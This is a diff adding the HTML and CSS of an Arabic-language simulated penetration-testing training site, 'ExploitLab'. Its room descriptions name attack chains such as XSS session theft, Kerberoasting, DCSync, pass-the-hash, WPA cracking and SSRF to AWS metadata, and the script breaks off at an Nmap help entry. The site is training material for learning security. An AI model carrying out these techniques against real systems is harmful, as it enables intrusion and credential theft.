@@ -1,0 +1,1623 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>منصة محاكاة أدوات Kali Linux</title>
+<style>
+:root{color-scheme:dark;--bg:#0a0e16;--bg2:#0e1420;--pn:#121a28;--bd:#223047;--tx:#e8eef5;--mu:#8a9bb0;--gr:#26e07f;--bl:#4aa3ff;--rd:#ff4d6d;--yl:#ffb84d;--ac:#ff4d6d;--ac2:#b3123f;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}
+:root[data-theme="ocean"]{--bg:#081018;--bg2:#0b1520;--pn:#101c28;--bd:#1d3346;--tx:#e3eef6;--mu:#7fa0b8;--gr:#2ee0d6;--bl:#4aa3ff;--rd:#ff6b6b;--yl:#ffc857;--ac:#00c2ff;--ac2:#0077b3}
+:root[data-theme="light"]{color-scheme:light;--bg:#f3f5f9;--bg2:#ffffff;--pn:#ffffff;--bd:#dde3ec;--tx:#182433;--mu:#5b6b80;--gr:#0f9d58;--bl:#1565c0;--rd:#d32f4f;--yl:#b8750c;--ac:#d32f4f;--ac2:#9e1f3a}
+*{box-sizing:border-box}html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body{margin:0;background:
+  radial-gradient(ellipse 900px 400px at 50% -10%, color-mix(in srgb,var(--ac) 14%,transparent), transparent),
+  var(--bg);color:var(--tx);font-family:"Segoe UI",Tahoma,Arial,sans-serif;line-height:1.6;transition:background .25s,color .25s}
+header{padding:20px 14px 16px;text-align:center;border-bottom:1px solid var(--bd);background:linear-gradient(180deg,color-mix(in srgb,var(--ac2) 16%,transparent),transparent)}
+h1{margin:0;font-size:22px;font-weight:800;letter-spacing:.3px;color:var(--tx);text-shadow:0 0 18px color-mix(in srgb,var(--ac) 45%,transparent)}
+h1 .acc{color:var(--ac)}
+header p{margin:6px 0 0;color:var(--mu);font-size:13px}
+#themebtn{position:fixed;top:14px;insel-inline-start:14px;left:14px;z-index:30;background:var(--pn);color:var(--tx);border:1px solid var(--bd);border-radius:20px;padding:7px 14px;font:inherit;font-size:12px;cursor:pointer;box-shadow:0 2px 10px rgba(0,0,0,.35)}
+.bar{height:8px;background:var(--bd);border-radius:8px;margin:10px auto 0;max-width:420px;overflow:hidden;box-shadow:inset 0 0 0 1px color-mix(in srgb,var(--bd) 60%,transparent)}.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--ac2),var(--ac));transition:width .4s}
+main{display:grid;grid-template-columns:210px 1fr;gap:14px;padding:14px;max-width:1120px;margin:auto}
+@media(max-width:760px){main{grid-template-columns:1fr}#themebtn{position:static;display:inline-block;margin-top:8px}}
+nav{display:flex;flex-direction:column;gap:6px}
+@media(max-width:760px){nav{flex-direction:row;overflow-x:auto;padding-bottom:4px}}
+nav button{background:var(--pn);color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:9px 12px;text-align:right;cursor:pointer;font:inherit;white-space:nowrap;transition:border-color .15s,transform .1s}
+nav button:hover{border-color:color-mix(in srgb,var(--ac) 50%,var(--bd));transform:translateY(-1px)}
+nav button.on{border-color:var(--ac);color:var(--ac);box-shadow:0 0 0 1px color-mix(in srgb,var(--ac) 35%,transparent)}
+.card{background:linear-gradient(180deg,color-mix(in srgb,var(--pn) 100%,transparent),var(--pn));border:1px solid var(--bd);border-radius:14px;padding:16px;min-width:0;box-shadow:0 8px 24px rgba(0,0,0,.25)}
+.card h2{margin:0 0 4px;font-size:19px;font-weight:700;color:var(--tx)}.d{color:var(--mu);font-size:14px;margin:0 0 10px}
+details{background:#0e151d;border-radius:6px;padding:8px 12px;margin-bottom:10px;font-size:14px}summary{cursor:pointer;color:var(--bl)}
+pre.f{direction:ltr;text-align:left;margin:6px 0;color:var(--yl);font:12px Consolas,monospace;white-space:pre-wrap}
+.task{background:#0e151d;border-right:3px solid var(--yl);padding:10px 12px;border-radius:6px;margin-bottom:10px}.task b{color:var(--yl)}
+#term{background:#05080b;border:1px solid var(--bd);border-radius:8px;direction:ltr;text-align:left;font:13px/1.5 Consolas,Menlo,monospace;height:290px;overflow:auto;padding:10px;white-space:pre-wrap;word-break:break-word}
+.pr{color:var(--gr)}.er{color:var(--rd)}.in{color:var(--bl)}.nt{color:var(--yl);direction:rtl;text-align:right;font-family:Tahoma,Arial,sans-serif}
+.row{display:flex;gap:6px;margin-top:8px}
+#cmd{flex:1;min-width:0;direction:ltr;text-align:left;background:#05080b;color:var(--gr);border:1px solid var(--bd);border-radius:8px;padding:10px;font:14px Consolas,Menlo,monospace}
+button.b{background:var(--bd);color:var(--tx);border:0;border-radius:8px;padding:8px 14px;cursor:pointer;font:inherit;transition:filter .15s,transform .1s}
+button.b:hover{filter:brightness(1.18)}button.b:active{transform:scale(.97)}
+#themebtn:hover{filter:brightness(1.2)}
+.ctl{display:flex;gap:6px;margin-top:8px;flex-wrap:wrap}
+#qz{margin-top:12px}#qz .o{display:block;width:100%;text-align:right;margin:6px 0;background:#0e151d;color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:8px;cursor:pointer;font:inherit}
+.warn{font-size:12px;color:var(--mu);text-align:center;padding:10px}
+.tabs{display:flex;flex-wrap:wrap;justify-content:center;gap:8px;padding:12px 10px 4px;max-width:1120px;margin:auto}
+.tabs button{border-radius:20px!important;font-size:13px;padding:8px 16px!important;border:1px solid var(--bd)!important;transition:all .15s}
+.tabs button:hover{transform:translateY(-1px);border-color:color-mix(in srgb,var(--ac) 50%,var(--bd))}
+.tabs button.on{background:linear-gradient(135deg,var(--ac2),var(--ac));border:1px solid transparent!important;color:#fff!important;box-shadow:0 4px 14px color-mix(in srgb,var(--ac) 40%,transparent)}
+#mterm{background:#05080b;border:1px solid var(--bd);border-radius:8px;direction:ltr;text-align:left;font:13px/1.5 Consolas,Menlo,monospace;height:290px;overflow:auto;padding:10px;white-space:pre-wrap;word-break:break-word}
+#mnav button{background:var(--pn);color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:9px 12px;text-align:right;font:inherit;white-space:nowrap;width:100%;margin-bottom:6px;cursor:default}
+#mnav button.now{border-color:var(--gr);color:var(--gr)}#mnav button.done{color:var(--mu)}
+#mrep{margin-top:12px;padding:12px;background:#0e151d;border-radius:8px;display:none}
+.hostgrid{display:flex;gap:18px;justify-content:center;flex-wrap:wrap;margin:10px 0;padding:12px;background:color-mix(in srgb,var(--bg2) 70%,transparent);border-radius:12px;border:1px solid var(--bd)}
+.host{width:92px;text-align:center;font-size:40px;position:relative;transition:filter .3s}
+.host small{display:block;font-size:11px;color:var(--mu);margin-top:2px}
+.host .otag{display:none;color:var(--rd);font-size:10px;font-weight:bold;white-space:nowrap}
+.host.owned{filter:drop-shadow(0 0 12px var(--rd)) saturate(2) hue-rotate(320deg);animation:hpulse 1s infinite alternate}
+.host.owned .otag{display:block}
+.host.owned::after{content:"⚡";position:absolute;top:-14px;right:-8px;font-size:30px;animation:hflash .35s infinite alternate}
+@keyframes hpulse{from{transform:scale(1)}to{transform:scale(1.08)}}
+@keyframes hflash{from{opacity:.25}to{opacity:1}}
+#eloot{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px}
+#eloot .li{background:#0e151d;border:1px solid var(--bd);border-radius:8px;padding:6px 10px;font-size:12px;color:var(--mu)}
+#eloot .li.got{border-color:var(--gr);color:var(--gr)}
+#enav button,#cnav button{background:var(--pn);color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:8px 10px;text-align:right;font:inherit;font-size:12px;white-space:normal;width:100%;margin-bottom:6px;cursor:pointer}
+#enav button.on,#cnav button.on{border-color:var(--gr);color:var(--gr)}#enav button.done,#cnav button.done{opacity:.6}
+.zonerow{display:flex;align-items:center;justify-content:center;gap:10px;flex-wrap:wrap;margin:10px 0;padding:14px;background:#05080b;border-radius:10px}
+.zone{border:1px dashed var(--bd);border-radius:12px;padding:10px 14px;display:flex;flex-direction:column;align-items:center;gap:6px;min-width:100px;background:color-mix(in srgb,var(--bg2) 60%,transparent)}
+.zone h4{margin:0 0 2px;font-size:11px;color:var(--mu);font-weight:normal}
+.zarrow{font-size:22px;color:var(--mu)}
+.host.pivot{box-shadow:0 0 0 2px var(--bl)}
+#cert{display:none;margin:12px;padding:24px;border:3px double var(--yl);border-radius:12px;text-align:center;background:var(--pn)}
+#cert input{background:transparent;color:var(--gr);border:0;border-bottom:1px solid var(--yl);font:20px Tahoma;text-align:center}
+@media print{body>*:not(#cert){display:none!important}#cert{display:block!important;color:#000;background:#fff;border-color:#000}#cert input{color:#000}.np{display:none}}
+
+.taggrp{max-width:1120px;margin:6px auto 0}
+.tagh{text-align:center;font-size:12px;color:var(--mu);margin:8px 0 2px}
+.comp-mode [id$="hb"]{display:none!important}
+@media(max-width:760px){.ctl{gap:4px}.ctl button.b{font-size:12px;padding:7px 10px}.taggrp .tabs button{font-size:12px;padding:7px 12px!important}}
+
+#homefab{position:fixed;top:14px;right:14px;left:auto;z-index:30;background:var(--pn);color:var(--tx);border:1px solid var(--bd);border-radius:20px;padding:7px 14px;font:inherit;font-size:12px;cursor:pointer;box-shadow:0 2px 10px rgba(0,0,0,.35)}
+.rcard{background:#0e151d;border:1px solid var(--bd);border-radius:12px;padding:12px 14px;display:grid;gap:6px}
+.rcard .rtop{display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap}
+.rdiff{font-size:11px;padding:2px 8px;border-radius:10px;border:1px solid var(--bd)}
+.rdiff.e{color:var(--gr);border-color:var(--gr)}.rdiff.m{color:var(--yl);border-color:var(--yl)}.rdiff.h{color:var(--rd);border-color:var(--rd)}.rdiff.v{color:var(--bl);border-color:var(--bl)}
+.rtag{font-size:11px;color:var(--mu);border:1px solid var(--bd);border-radius:10px;padding:1px 7px}
+.rgrid{display:grid;gap:10px;grid-template-columns:repeat(auto-fill,minmax(240px,1fr))}
+.rbtn{justify-self:start;margin-top:2px}
+.badge{display:flex;align-items:center;gap:6px;border:1px solid var(--bd);border-radius:20px;padding:5px 12px;font-size:12px;background:#0e151d}
+.badge.locked{opacity:.35;filter:grayscale(1)}
+.badge.on{border-color:var(--gr);color:var(--gr)}
+.quizopt{display:block;width:100%;text-align:right;margin:4px 0;background:#0e151d;color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:8px 10px;cursor:pointer;font:inherit;font-size:14px}
+.quizopt.right{border-color:var(--gr);color:var(--gr)}
+.quizopt.wrong{border-color:var(--rd);color:var(--rd)}
+.quizopt:disabled{cursor:default}
+@media(max-width:760px){#homefab{top:10px;right:10px;font-size:11px;padding:6px 10px}}
+</style>
+</head>
+<body>
+<button id="themebtn">🎨 الثيم: داكن</button>
+<button id="homefab">🏠 الغرف</button>
+<header>
+<h1>🐉 <span class="acc">Exploit</span>Lab <span style="font-weight:400;font-size:14px;color:var(--mu)">| منصة محاكاة اختبار الاختراق</span></h1>
+<p>تدرّب على أشهر أدوات الفحص واستغلال الثغرات داخل طرفية محاكاة آمنة — لا يتم تنفيذ أي هجوم حقيقي</p>
+<div class="bar"><i id="pb"></i></div>
+<p id="st"></p>
+<button class="b np" id="cb2" style="display:none;margin-top:6px">🎓 شهادة الإتمام</button>
+</header>
+<div style="text-align:center;margin:8px 0 0">
+<button class="b" id="compbtn">⏱ وضع المسابقة: متوقف</button> <span id="comptime" style="display:none;font:14px Consolas,monospace;color:var(--gr)"></span>
+<button class="b" id="promobtn">🎬 شاهد الفيديو التعريفي</button>
+<div style="max-width:640px;margin:8px auto 0"><video id="promovid" controls style="display:none;width:100%;max-height:360px;border-radius:10px;background:#000"><source src="promo-video.mp4" type="video/mp4"></video></div>
+</div>
+<div id="legacyNav" style="display:none">
+<div class="tabs"><button class="b on" id="tabH">🏠 الرئيسية</button></div>
+<div class="taggrp"><div class="tagh">🟢 أساسيات</div><div class="tabs" style="padding-top:0"><button class="b" id="tabT">🛠 تدريب الأدوات</button></div></div>
+<div class="taggrp"><div class="tagh">🔴 هجومي (Red Team)</div><div class="tabs" style="padding-top:0"><button class="b" id="tabM">🎯 سيناريو TechOman</button><button class="b" id="tabA">🕸️ ثغرات تطبيق ويب</button><button class="b" id="tabE">💥 مختبر الثغرات</button><button class="b" id="tabU">🕵️ هدف مجهول</button><button class="b" id="tabC">🏢 اختراق شبكة مؤسسية</button><button class="b" id="tabP">📧 تصيد + Kerberoasting</button><button class="b" id="tabV">🔐 ثغرة VPN + Pass-the-Hash</button><button class="b" id="tabW">📶 اختراق لاسلكي</button><button class="b" id="tabL">☁️ اختراق سحابي</button></div></div>
+<div class="taggrp"><div class="tagh">🔵 دفاعي (Blue Team)</div><div class="tabs" style="padding-top:0"><button class="b" id="tabB">🛡 تحليل السجلات</button><button class="b" id="tabI">🧩 إعادة بناء الخط الزمني</button></div></div>
+</div>
+<main id="homeView" style="grid-template-columns:1fr">
+<nav id="hnav" style="display:none"></nav>
+<section class="card">
+<h2>🏠 مركز التدريب</h2><p class="d">تصفّح الغرف أدناه وتابع تقدمك ونقاطك وشاراتك.</p>
+<div id="homeRank" style="margin:8px 0"></div>
+<div id="homeBadges" style="display:flex;flex-wrap:wrap;gap:8px;margin:10px 0"></div>
+</section>
+<div id="homeStats"></div>
+</main>
+<main id="lxView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🐧 تعلّم Linux — تدريب على الطرفية</h2>
+<p class="d">📨 <b>مهمتك:</b> طلب منك مدير تقنية المعلومات فحص وتنظيف جهاز أحد الموظفين قبل عطلة نهاية الأسبوع — تأكد أن الملفات مرتّبة، الصلاحيات سليمة، لا عمليات مريبة، والاتصال بالشبكة سليم. طرفية Linux حقيقية بنظام ملفات وهمي كامل، بأوامر فعلية لا محاكاة مظهرية. أنجز المهام بأي ترتيب تريد.</p>
+<div id="lxstats" style="margin-bottom:4px"></div>
+<div id="lxchecklist" style="display:grid;gap:4px;margin-bottom:8px"></div>
+<div id="lxterm" aria-live="polite"></div>
+<div class="row"><input id="lxcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب أمر Linux ثم Enter (جرّب: help)"><button class="b" id="lxgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="lxhb">💡 تلميح</button><button class="b" id="lxcl">مسح الشاشة</button><button class="b" id="lxrs">↺ إعادة تهيئة النظام</button></div>
+<div id="lxrep"></div><div id="lxqz"></div>
+</section>
+</main>
+<main id="toolsView" style="display:none">
+<nav id="nav"></nav>
+<section class="card">
+<h2 id="tn"></h2><p class="d" id="td"></p>
+<details open><summary>📖 الدرس: متى وكيف نستخدم الأداة؟</summary><div id="ls"></div></details>
+<div class="task" id="tk"></div>
+<div id="term" aria-live="polite"></div>
+<div class="row"><input id="cmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter (جرّب: ls ، ping 10.0.0.5 ، nmap --help)"><button class="b" id="go">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="hb">💡 تلميح (-3)</button><button class="b" id="sb">👁 عرض الحل (بدون نقاط)</button><button class="b" id="nb">المهمة التالية ⬅</button><button class="b" id="cl">مسح</button></div>
+<div id="qz"></div>
+</section>
+</main>
+<main id="missionView" style="display:none">
+<nav id="mnav"></nav>
+<section class="card">
+<h2>🎯 اختراق TechOman</h2><p class="d">شركة وهمية — شبكة 10.0.0.0/24. اتبع مراحل الاستطلاع والاستغلال بالترتيب.</p>
+<div class="task" id="mtk"></div>
+<div id="mterm" aria-live="polite"></div>
+<div class="row"><input id="mcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="mgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="mhb">💡 تلميح</button><button class="b" id="mcl">مسح</button></div>
+<div id="mrep"></div><div id="mqz"></div>
+</section>
+</main>
+<main id="eternalView" style="display:none">
+<nav id="enav"></nav>
+<section class="card">
+<h2 id="etitle"></h2><p class="d" id="edesc"></p>
+<div class="hostgrid" id="ehosts"></div>
+<div class="task" id="etk"></div>
+<div id="eterm" aria-live="polite"></div>
+<div class="row"><input id="ecmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="ego">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="ehb">💡 تلميح</button><button class="b" id="ecl">مسح</button></div>
+<div id="eloot"></div>
+<div id="equiz"></div>
+<div id="erep"></div><div id="eqz"></div>
+</section>
+</main>
+<main id="unknownView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🕵️ هدف مجهول</h2>
+<p class="d">لا نخبرك باسم الثغرة. قد يكون التحدي هدفاً شبكياً (افحصه واكتشف الخدمة والإصدار) أو جهازاً لديك فيه شل محدود (تحقق من إصدار النواة) — في الحالتين عليك أنت تحديد الاستغلال المناسب.</p>
+<div class="hostgrid" id="uhosts"></div>
+<div class="row"><button class="b" id="unew">🎲 ابدأ تحدٍ جديد</button></div>
+<div class="task" id="utk"></div>
+<div id="uterm" aria-live="polite"></div>
+<div class="row"><input id="ucmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="ugo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="uhb">💡 تلميح (-10)</button><button class="b" id="ucl">مسح</button><button class="b" id="uadm">🔑 المشرف</button></div>
+<div id="uadp" style="display:none"></div>
+<div id="urep"></div>
+</section>
+</main>
+<main id="corpView" style="display:none">
+<nav id="cnav"></nav>
+<section class="card">
+<h2 id="ctitle"></h2>
+<p class="d" id="cdesc"></p>
+<div class="zonerow" id="czones"></div>
+<p id="cpivot" class="d" style="margin:4px 0"></p>
+<div class="task" id="ctk"></div>
+<div id="cterm" aria-live="polite"></div>
+<div class="row"><input id="ccmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="cgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="chb">💡 تلميح</button><button class="b" id="ccl">مسح</button></div>
+<div id="crep"></div><div id="cqz"></div>
+</section>
+</main>
+<main id="phishView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📧 تصيد احتيالي + Kerberoasting + DCSync</h2>
+<p class="d">سيناريو شامل: لا يوجد خادم ويب مكشوف هنا — الاختراق يبدأ من موظف يفتح مرفقاً خبيثاً، ثم استغلال ضعف في تصميم Kerberos للوصول لصلاحيات الدومين الكاملة.</p>
+<div class="zonerow" id="pzones"></div>
+<p id="ppivot" class="d" style="margin:4px 0"></p>
+<div class="task" id="ptk"></div>
+<div id="pterm" aria-live="polite"></div>
+<div class="row"><input id="pcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="pgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="phb">💡 تلميح</button><button class="b" id="pcl">مسح</button></div>
+<div id="prep"></div><div id="pqz"></div>
+</section>
+</main>
+<main id="vpnView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🔐 ثغرة بوابة VPN + Pass-the-Hash</h2>
+<p class="d">سيناريو شامل: جهاز حافة (Edge) مكشوف للإنترنت وغير محدّث يمنح موطئ قدم مباشراً داخل الشبكة، ثم انتشار سريع عبر إعادة استخدام كلمة مرور مسؤول محلي واحدة على عدة أجهزة.</p>
+<div class="zonerow" id="vzones"></div>
+<p id="vpivot" class="d" style="margin:4px 0"></p>
+<div class="task" id="vtk"></div>
+<div id="vterm" aria-live="polite"></div>
+<div class="row"><input id="vcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="vgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="vhb">💡 تلميح</button><button class="b" id="vcl">مسح</button></div>
+<div id="vrep"></div><div id="vqz"></div>
+</section>
+</main>
+<main id="cloudView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>☁️ اختراق سحابي (AWS) — SSRF إلى تصعيد صلاحيات IAM</h2>
+<p class="d">لا يوجد خوادم أو شبكات تقليدية هنا — الهدف تطبيق ويب يعمل على AWS، والثغرة في طلب روابط خارجية (SSRF) تصل لخدمة البيانات الوصفية الداخلية.</p>
+<div class="zonerow" id="clzones"></div>
+<p id="clpivot" class="d" style="margin:4px 0"></p>
+<div class="task" id="cltk"></div>
+<div id="clterm" aria-live="polite"></div>
+<div class="row"><input id="clcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="clgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="clhb">💡 تلميح</button><button class="b" id="clcl">مسح</button></div>
+<div id="clrep"></div><div id="clqz"></div>
+</section>
+</main>
+<main id="wifiView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📶 اختراق شبكة لاسلكية (WPA Handshake)</h2>
+<p class="d">التقط مصافحة WPA عبر إجبار جهاز متصل على إعادة الاتصال (Deauth)، ثم اكسرها دون اتصال بالإنترنت — أو جرّب مساراً بديلاً أسرع.</p>
+<div class="zonerow" id="wlzones"></div>
+<div class="task" id="wltk"></div>
+<div id="wlterm" aria-live="polite"></div>
+<div class="row"><input id="wlcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="wlgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="wlhb">💡 تلميح</button><button class="b" id="wlcl">مسح</button></div>
+<div id="wlrep"></div><div id="wlqz"></div>
+</section>
+</main>
+<main id="webappView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🕸️ ثغرات تطبيق ويب متعددة الطبقات</h2>
+<p class="d">تطبيق واحد يحمل عدة ثغرات مترابطة: XSS مخزّنة تسرق جلسة المدير، ثم IDOR يكشف بيانات حساسة، ثم رفع ملف غير مقيّد يحقق تنفيذ أوامر كاملاً.</p>
+<div class="hostgrid" id="wahosts"></div>
+<div class="task" id="watk"></div>
+<div id="waterm" aria-live="polite"></div>
+<div class="row"><input id="wacmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="wago">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="wahb">💡 تلميح</button><button class="b" id="wacl">مسح</button></div>
+<div id="warep"></div><div id="waqz"></div>
+</section>
+</main>
+<main id="irView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🧩 إعادة بناء الخط الزمني — فريق الاستجابة للحوادث</h2>
+<p class="d">6 أسطر من سجلات حادثة اختراق فعلية (مبنية على سيناريو VPN + Pass-the-Hash) وصلتك بترتيب عشوائي. استخدم ▲▼ لإعادة ترتيبها زمنياً، ثم تحقق من إجابتك.</p>
+<div class="row"><button class="b" id="irshuffle">🔀 خلط جديد</button><button class="b" id="ircheck">✅ تحقق من الترتيب</button></div>
+<div id="irlist"></div>
+<div id="irscore"></div>
+</section>
+</main>
+<main id="blueView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🛡 تحليل سجلات — وضع Blue Team</h2>
+<p class="d">هذه سجلات خادم TechOman خلال نفس الهجوم. حدد أي سطر مشبوه وأيها طبيعي، ثم اقرأ السبب.</p>
+<p id="blscore"></p>
+<div id="bllist"></div>
+</section>
+</main>
+<main id="fmView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🧠 تحليل الذاكرة (Memory Forensics)</h2>
+<p class="d">جهاز موظف يُشتبه بإصابته. حمّلنا تفريغاً (Dump) لذاكرته. استخدم أوامر تحليل الذاكرة لكشف العملية الخبيثة ومسار استمرارها.</p>
+<div class="task" id="fmtk"></div>
+<div id="fmterm" aria-live="polite"></div>
+<div class="row"><input id="fmcmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="fmgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="fmhb">💡 تلميح</button><button class="b" id="fmcl">مسح</button></div>
+<div id="fmrep"></div><div id="fmqz"></div>
+</section>
+</main>
+<main id="pcView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📡 تحليل حركة الشبكة (PCAP)</h2>
+<p class="d">التُقطت حركة شبكة مشبوهة من جهاز الضحية. حلّل ملف الالتقاط خطوة بخطوة لتكتشف قناة القيادة والتحكم وما سُرّب من بيانات.</p>
+<div class="task" id="pctk"></div>
+<div id="pcterm" aria-live="polite"></div>
+<div class="row"><input id="pccmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="اكتب الأمر ثم Enter"><button class="b" id="pcgo">تنفيذ</button></div>
+<div class="ctl"><button class="b" id="pchb">💡 تلميح</button><button class="b" id="pccl">مسح</button></div>
+<div id="pcrep"></div><div id="pcqz"></div>
+</section>
+</main>
+<main id="fwView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🪟 تحليل سجلات الويندوز المتقدم</h2>
+<p class="d">ثلاثة أحداث من سجل أمان Windows لنفس الحادثة. اربط بينها لفهم ما حدث فعلياً.</p>
+<div id="fwbox"></div>
+</section>
+</main>
+<main id="fmwView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🦠 تحليل برمجية خبيثة ساكن (Static Malware Analysis)</h2>
+<p class="d">عيّنة مشبوهة وصلت عبر البريد. افحص بياناتها دون تشغيلها (تحليل ساكن) وأجب عن الأسئلة.</p>
+<div id="fmwbox"></div>
+</section>
+</main>
+<main id="femView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📧 تحليل رأس بريد تصيّدي (Email Header Forensics)</h2>
+<p class="d">رأس بريد إلكتروني (Header) كامل وصل لأحد الموظفين. افحصه لتحديد هل هو تصيّد أم بريد شرعي.</p>
+<div id="femwbox"></div>
+</section>
+</main>
+<main id="cocView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📜 سلسلة حفظ الأدلة (Chain of Custody)</h2>
+<p class="d">فهم الإجراءات القانونية الصحيحة للتعامل مع أدلة رقمية، حتى تبقى مقبولة أمام القضاء.</p>
+<div id="cocbox"></div>
+</section>
+</main>
+<main id="rptView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>📝 كتابة تقرير حادثة (Incident Report)</h2>
+<p class="d">بعد أي اختراق، التقرير الاحترافي الدقيق لا يقل أهمية عن الاكتشاف نفسه. اختر أدق صياغة لكل عنصر من عناصر التقرير.</p>
+<div id="rptbox"></div>
+</section>
+</main>
+<main id="stegView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🖼️ إخفاء المعلومات (Steganography)</h2>
+<p class="d">افحص بيانات EXIF الوصفية التالية لصورة مشبوهة، وفُكّ ترميزها لتستخرج الرسالة المخفية.</p>
+<pre class="f" id="stegmeta" dir="ltr" style="white-space:pre-wrap;background:#0e151d;border:1px solid var(--bd);border-radius:8px;padding:10px"></pre>
+<div class="row"><input id="stegans" autocomplete="off" placeholder="اكتب الرسالة بعد فك الترميز"><button class="b" id="steggo">تحقق</button></div>
+<div class="ctl"><button class="b" id="steghb">💡 تلميح</button></div>
+<div id="stegrep"></div>
+</section>
+</main>
+<main id="qbView" style="display:none;grid-template-columns:1fr">
+<section class="card">
+<h2>🧪 بنك الأسئلة الشامل</h2>
+<p class="d">اختبر نفسك بأسئلة عشوائية مسحوبة من كل أقسام المنصة: الأدوات، الهجومي، والدفاعي. اختر التصنيف والعدد وابدأ.</p>
+<div class="row">
+<select id="qbcat"><option value="all">كل الأقسام</option><option value="🛠 أدوات">🛠 أدوات</option><option value="🔴 هجومي">🔴 هجومي</option><option value="🔵 دفاعي">🔵 دفاعي</option></select>
+<select id="qbcnt"><option value="5">5 أسئلة</option><option value="10" selected>10 أسئلة</option><option value="15">15 سؤالاً</option><option value="20">20 سؤالاً</option></select>
+<button class="b" id="qbgo">🎲 ابدأ اختبار جديد</button>
+</div>
+<div id="qbbox"></div>
+</section>
+</main>
+<div id="legacyNav2" style="display:none">
+<button class="b" id="tabLX">🐧 تعلّم Linux</button>
+<button class="b" id="tabQB">🧪 بنك الأسئلة</button>
+<button class="b" id="tabFM">🧠 تحليل الذاكرة</button>
+<button class="b" id="tabPC">📡 تحليل حركة الشبكة</button>
+<button class="b" id="tabFW">🪟 سجلات الويندوز المتقدمة</button>
+<button class="b" id="tabFMW">🦠 تحليل برمجية خبيثة</button>
+<button class="b" id="tabFEM">📧 تحليل رأس بريد تصيّدي</button>
+<button class="b" id="tabCOC">📜 سلسلة حفظ الأدلة</button>
+<button class="b" id="tabRPT">📝 كتابة تقرير حادثة</button>
+<button class="b" id="tabSTEG">🖼️ إخفاء المعلومات</button>
+</div>
+<div id="cert"><h2>🎓 شهادة إتمام</h2><p>تشهد منصة محاكاة Kali Linux بأن</p><p><input id="nm" placeholder="اكتب اسمك" size="18"></p><p>أتمّ جميع مهام الأدوات بنجاح</p><p id="cp"></p><button class="b np" onclick="window.print()">🖨 طباعة</button></div>
+<div class="warn">⚠️ للأغراض التعليمية فقط. الهدف 10.0.0.5 جهاز وهمي داخل المحاكاة. لا تفحص أي نظام دون إذن كتابي من مالكه.</div>
+<script>
+const LV=["مبتدئ","متوسط","متقدم"];
+// مهمة: [مستوى, نص, [regex للأمر], الحل, المخرجات, ملاحظة تفسيرية]
+const T=[
+{n:"Nmap",b:"nmap",d:"اكتشاف الأجهزة والمنافذ والخدمات",w:"أول خطوة في أي اختبار: معرفة ما هو مفتوح على الهدف.",f:"nmap [options] <target>\n-sV  service versions\n-O   OS detection\n-A   aggressive (all)\n-p   ports (e.g. -p 80,443)\n-sS  SYN scan\n-oN  save output to file",
